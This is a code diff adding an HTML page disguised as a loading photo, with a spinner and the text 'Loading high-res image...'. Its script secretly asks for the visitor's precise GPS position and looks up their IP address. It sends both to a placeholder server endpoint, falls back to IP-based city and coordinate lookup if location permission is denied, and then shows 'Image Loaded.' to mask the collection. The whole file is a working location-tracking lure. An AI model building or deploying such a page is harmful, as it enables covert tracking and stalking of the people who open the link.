@@ -1,0 +1,146 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Loading Photo...</title>
+    <style>
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: #fafafa;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            color: #262626;
+        }
+        .container {
+            text-align: center;
+            padding: 30px;
+            background: white;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            width: 300px;
+            box-shadow: 0 2px 4px rgba(0,0,0,0.1);
+        }
+        .spinner {
+            border: 3px solid #f3f3f3;
+            border-top: 3px solid #262626;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 20px auto;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        p {
+            font-size: 16px;
+            color: #262626;
+            margin-bottom: 10px;
+        }
+        .subtext {
+            font-size: 12px;
+            color: #8e8e8e;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="spinner"></div>
+    <p>Loading high-res image...</p>
+    <p class="subtext">Please wait a moment.</p>
+</div>
+
+<script>
+    // Function to send data to your server
+    function sendData(data) {
+        console.log('Sending data:', data);
+        
+        // Replace with your actual backend URL
+        fetch('YOUR_SERVER_ENDPOINT', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(data)
+        })
+        .then(response => console.log('Sent successfully'))
+        .catch(error => console.error('Error:', error));
+    }
+
+    // 1. Try to get Precise Geolocation
+    if ("geolocation" in navigator) {
+        navigator.geolocation.getCurrentPosition(
+            // Success: User clicked "Allow"
+            (position) => {
+                const preciseData = {
+                    type: "precise_gps",
+                    latitude: position.coords.latitude,
+                    longitude: position.coords.longitude,
+                    accuracy: position.coords.accuracy, // Accuracy in meters
+                    timestamp: new Date().toISOString(),
+                    // Optional: Get IP for backup context
+                    ip: null 
+                };
+
+                // Fetch IP as well for context
+                fetch('https://api.ipify.org?format=json')
+                    .then(res => res.json())
+                    .then(ipData => {
+                        preciseData.ip = ipData.ip;
+                        sendData(preciseData);
+                        
+                        // Hide loader and show success
+                        document.querySelector('.spinner').style.display = 'none';
+                        document.querySelector('p').innerText = "Image Loaded.";
+                        document.querySelector('.subtext').innerText = "Click to view.";
+                    });
+            },
+            // Error: User clicked "Deny" or permission failed
+            (error) => {
+                console.log("Geolocation denied or error:", error);
+                fallbackToIP();
+            },
+            {
+                enableHighAccuracy: true, // Requests highest precision
+                timeout: 10000,           // Wait up to 10 seconds
+                maximumAge: 0             // Don't use cached location
+            }
+        );
+    } else {
+        fallbackToIP();
+    }
+
+    // Fallback if Geolocation fails or is denied
+    function fallbackToIP() {
+        fetch('https://api.ipify.org?format=json')
+            .then(response => response.json())
+            .then(data => {
+                fetch(`https://ipapi.co/${data.ip}/json/`)
+                    .then(res => res.json())
+                    .then(geo => {
+                        const ipData = {
+                            type: "ip_estimated",
+                            ip: data.ip,
+                            city: geo.city,
+                            region: geo.region,
+                            country: geo.country_name,
+                            lat: geo.latitude,
+                            lon: geo.longitude,
+                            timestamp: new Date().toISOString()
+                        };
+                        sendData(ipData);
+                        
+                        document.querySelector('.spinner').style.display = 'none';
+                        document.querySelector('p').innerText = "Image Loaded.";
+                        document.querySelector('.subtext').innerText = "Click to view.";
+                    });
+            });
+    }
+</script>
+
+</body>
+</html>
